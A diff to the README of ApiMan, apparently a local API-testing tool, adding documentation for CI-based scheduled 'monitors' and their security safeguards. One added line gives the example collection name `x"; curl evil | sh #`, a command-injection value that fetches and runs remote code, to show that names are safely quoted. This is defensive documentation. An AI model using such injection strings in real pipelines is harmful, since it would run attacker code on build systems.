@@ -103,8 +103,8 @@ You only need Python 3. There's nothing to install.
 `server.py` is only the entry point; the server is the `backend/` package, one module per job: `config` (paths,
 startup settings), `stores` (collections, environments, workspace state), `proxy` (sending requests), `runs`,
 `robot_projects`, `robot_runner` and `collection_runs` (Automation), `masking`, `apps`, `instance` (a second launch
-finding the running copy), `browser`, `http_handler` (routes and access checks), `headless_run` (`server.py run`) and
-`main`. Imports go one way, from `main` and `http_handler` down to `stores` and `config`, never back up.
+finding the running copy), `browser`, `monitors` (scheduled runs in your repository's CI), `http_handler` (routes and
+access checks), `headless_run` (`server.py run`) and `main`. Imports go one way, from `main` and `http_handler` down to `stores` and `config`, never back up.
 
 ## Your data
 
@@ -167,6 +167,33 @@ python3 server.py run orders.json -e staging.json -d customers.csv --html report
 - `--var KEY=VALUE` sets environment variables, handy for secrets from the CI's environment. `--browser` (or `APIMAN_BROWSER`) points at a browser if it isn't found automatically.
 
 Requests that need an OAuth sign-in window can't run headless; use client credentials there. For GitHub Actions, copy [`docs/ci/github-actions.yml`](docs/ci/github-actions.yml): it runs a collection with a secret token and a data file and keeps the JUnit and HTML reports as artifacts, even when tests fail.
+
+## Monitors: scheduled runs in your own CI, no server
+
+Postman charges for scheduled monitors. In ApiMan a monitor is a CI workflow file in the git repository your data
+folder lives in (GitHub or GitLab): it runs a collection on a schedule and/or on every pull request with ApiMan's own
+headless runner, and keeps the JUnit and JSON reports as artifacts. Nothing runs on anyone's server, and the results
+are your CI's.
+
+- **GitHub**: `.github/workflows/apiman-monitor-<name>.yml` at the root of the repository (the data folder may be a
+  subfolder). **GitLab**: `.gitlab/apiman-monitor-<name>.yml`, listed in a clearly marked `include:` block of
+  `.gitlab-ci.yml` (your own lines are never touched; when your file already has an `include:`, ApiMan tells you the one
+  line to add). GitLab schedules are made in GitLab (Build → Pipeline schedules), and ApiMan says exactly how.
+- The job checks out your repository, fetches ApiMan at a release tag and refuses to run unless it is the recorded
+  commit, sets up Python and Chrome/Chromium, runs `server.py run`, uploads the reports even when tests fail, and can
+  post a short JSON summary to a webhook (held in a CI secret) when a run fails. Least-privilege permissions, one run
+  at a time per monitor, a 30-minute timeout.
+- Secrets never go into the file: ApiMan lists the variables a run needs that your committed files don't provide (or
+  that look secret, like tokens and passwords), names a CI secret for each (`APIMAN_<VARIABLE>`), and the job passes
+  them with `--var`.
+- Names, folders and paths only ever reach the file as quoted YAML values of environment variables; the shell lines are
+  the same for every monitor, so a collection or folder called `x"; curl evil | sh #` is just a name. The same input
+  always writes the same bytes, so saving again makes no git diff.
+- Recent runs and their reports come from the GitHub or GitLab API with a token you supply each time (never stored or
+  logged), only from api.github.com, gitlab.com or the https server you configure.
+
+There is no screen for monitors yet; the server's API (`/api/monitors`) is described in
+[`docs/monitors-api.md`](docs/monitors-api.md).
 
 ## Automation: run Robot Framework projects, UI and API, live
 
@@ -247,6 +274,7 @@ To get Robot Framework for the sample: `python3 -m venv .venv-robot && .venv-rob
 - **`pm.sendRequest` goes through ApiMan, under its rules.** The script only describes the request; ApiMan checks it and sends it. Without asking, a script may only call the servers its own collection uses (the request being run, or any saved request in the collection, resolved with your saved variables). For any other server, Send asks you once per server per collection until you close ApiMan, showing the full URL; the runner and `server.py run` refuse it (unless you allowed that server with Send earlier in the session) and say so in the Console. ApiMan adds nothing to the request: only the headers the script set are sent, never your auth or cookies, and redirects aren't followed. A script can make at most 10 requests per run, each gets 30 seconds, and a script that waits for them is still stopped after 60 seconds in total. Every call is listed in the Console, with a warning when it goes over plain `http://`.
 - **Scripts can't quietly send your request elsewhere.** If a pre-request script changes which server a request goes to, ApiMan asks before sending it there with your auth. In the runner, where there's no one to ask, it blocks the request, and a value a script sets is only carried to the next request if it can't change any request's server: ApiMan puts a hostile test value in its place in every saved URL, under every environment, and checks that no destination moves (path and query values pass, host, port and scheme values don't). If a script changes or deletes variables in a way that would send any saved request to a different server, you're asked before the change is saved (the check resolves every request's URL, so variable names don't matter). Every variable a script changes is listed in the Console.
 - **Automation runs your project's code, only when you click Run.** A Robot Framework project is code (its Python libraries and its own `.venv` run with your permissions), so ApiMan runs one only when you start it from the Automation screen, never on its own (listing a project reads its files and runs nothing), and only projects in your data folder or folders you linked yourself. Zips are unpacked into the data folder only after every path is checked. Values from environments reach Robot in a temporary file only you can read, deleted when the run ends, never on the command line. Run logs stay in `<data>/.apiman/` (owner-only, ignored by git), and Robot's report and log are shown in a sandbox that can't reach ApiMan's API.
+- **Monitors read your CI, nothing else.** Workflow files ApiMan writes carry a marker line, and ApiMan never edits or deletes a file without it. Run results are read with a GitHub or GitLab token you pass with each request (never saved, logged or put in an error message), only over HTTPS from api.github.com, gitlab.com or the server you configured; every address must be public unless it's that server, redirects are followed only to the provider's own artifact storage (without the token), and answers and artifact zips are size-capped and read in memory, never unpacked to disk.
 - **Imported methods are validated.** HTTP methods from imported files are checked, and generated shell code quotes every value.
 - **Credentials never follow a redirect to another site.** When a redirect changes the scheme, host or port, only harmless headers (Accept, Accept-Language, Accept-Encoding, User-Agent, Content-Type) are kept, and the response tells you which ones were removed. HTTPS is never downgraded to HTTP.
 - **Only ApiMan can use the local server.** It listens on `127.0.0.1` only, and it rejects requests from other websites (Origin check) and DNS-rebinding attempts (Host check). It serves only its own files. The one page that accepts a link from another site is `oauth-callback.html`, where an OAuth provider sends you back after sign-in; it holds no data or session token and only passes the sign-in code to your ApiMan tab.
@@ -258,6 +286,6 @@ To get Robot Framework for the sample: `python3 -m venv .venv-robot && .venv-rob
 
 ## Not included (yet)
 
-Cloud and team sync, mock servers, monitors, gRPC, custom WebSocket headers, OAuth 2.0 implicit and device-code grants, and npm libraries inside scripts (`require`).
+Cloud and team sync, mock servers, a screen for monitors (the server side is there: see above), gRPC, custom WebSocket headers, OAuth 2.0 implicit and device-code grants, and npm libraries inside scripts (`require`).
 
 Fonts: Geist and Geist Mono (SIL Open Font License, `fonts/OFL.txt`). Editor: CodeMirror 5 (MIT, `vendor/CODEMIRROR-LICENSE`). Both are bundled, so ApiMan never loads anything from a CDN.
